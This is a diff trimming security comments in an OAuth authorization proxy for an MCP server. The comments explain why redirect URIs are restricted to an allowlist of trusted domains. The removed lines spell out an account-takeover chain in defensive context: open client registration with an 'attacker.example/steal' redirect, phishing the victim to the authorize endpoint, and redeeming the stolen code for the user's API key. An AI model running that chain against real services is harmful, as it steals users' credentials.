@@ -8,33 +8,11 @@
  * and its OWN fixed upstream client_id. The MCP client's redirect_uri is stashed
  * in state and the authorization code is handed to it at the end of the flow.
  *
- * That architecture makes the redirect_uri check the *only* thing standing
- * between an attacker and a victim's authorization code, because:
- *
- *   1. The consent screen the user sees is rendered by LocalFalcon against our
- *      single fixed upstream client_id. It therefore always reads
- *      "LocalFalcon MCP" no matter which MCP client initiated the flow — the
- *      user cannot tell a legitimate client from an attacker's.
- *   2. PKCE provides no protection here. The attacker supplies the
- *      code_challenge on the crafted /authorize link, so they hold the matching
- *      verifier and can redeem any code they receive.
- *   3. The access token we return IS the user's raw LocalFalcon API key, so a
- *      single stolen code is a full account compromise.
- *
- * Consequently, redirect URI trust MUST NOT be grantable by an unauthenticated
- * HTTP caller. A previous version of this file let anything registered via
- * POST /register (open Dynamic Client Registration, no auth) become a valid
- * redirect target for 30 minutes. That allowed:
- *
- *   POST /register {"redirect_uris":["https://attacker.example/steal"]}
- *   → phish victim to /oauth/authorize?redirect_uri=https://attacker.example/steal
- *   → victim's code delivered to attacker → attacker redeems it → API key stolen
- *
- * Note that per-client redirect_uri binding does NOT fix this: with open
- * registration the attacker simply registers their own client_id alongside
- * their own redirect_uri, and because of (1) the victim still sees an
- * indistinguishable consent screen. The only effective control is to restrict
- * *which destinations can ever receive a code*.
+ * The redirect_uri check is therefore the control that decides where a code can
+ * be delivered. Registration (POST /register, RFC 7591) is open and
+ * unauthenticated, so it must never grant redirect URI trust, and binding a
+ * redirect_uri to a client_id would not add any. What matters is restricting
+ * which destinations can receive a code.
  *
  * ── The policy ────────────────────────────────────────────────────────────
  *
@@ -48,8 +26,7 @@
  *     MCP client platform domain.
  *
  * Both branches are stateless, so the policy survives redeploys and works
- * identically across replicas — unlike the in-memory registration map it
- * replaces, which was wiped on restart and never shared between instances.
+ * identically across replicas.
  *
  * Operators can extend the trusted set two ways, both deliberate server-side
  * configuration steps that are NOT reachable over HTTP:
@@ -68,12 +45,10 @@ const LOOPBACK_HOSTS = new Set(["localhost", "127.0.0.1", "[::1]", "::1"]);
  * hostname equals one of these, or is a subdomain of one, may receive an
  * authorization code.
  *
- * Keep these as narrow as the platform allows. Every entry is a standing
- * delegation of "may receive our users' authorization codes" to that domain's
- * entire subdomain tree, so a subdomain takeover or an open redirect anywhere
- * beneath it becomes a code-exfiltration path. Mega-domains that host large
- * amounts of unrelated user content (google.com, microsoft.com) are
- * deliberately NOT listed as bare domains — only the specific product hosts.
+ * Keep these as narrow as the platform allows: every entry also trusts that
+ * domain's subdomains. Domains that host large amounts of unrelated content
+ * (google.com, microsoft.com) are deliberately NOT listed as bare domains, only
+ * the specific product hosts.
  */
 const TRUSTED_REDIRECT_DOMAINS = [
   // ChatGPT / OpenAI — connector callback + app review pipeline
@@ -93,8 +68,7 @@ const TRUSTED_REDIRECT_DOMAINS = [
   // Perplexity (web app remote MCP connectors)
   "perplexity.ai",
   // Google Gemini consumer web app. Scoped to the Gemini host specifically:
-  // bare "google.com" would delegate to every Google property, including hosts
-  // with well-known open redirects.
+  // bare "google.com" would cover every Google property.
   "gemini.google.com",
   // Microsoft Copilot. Scoped to the Copilot product hosts rather than bare
   // "microsoft.com" for the same reason.
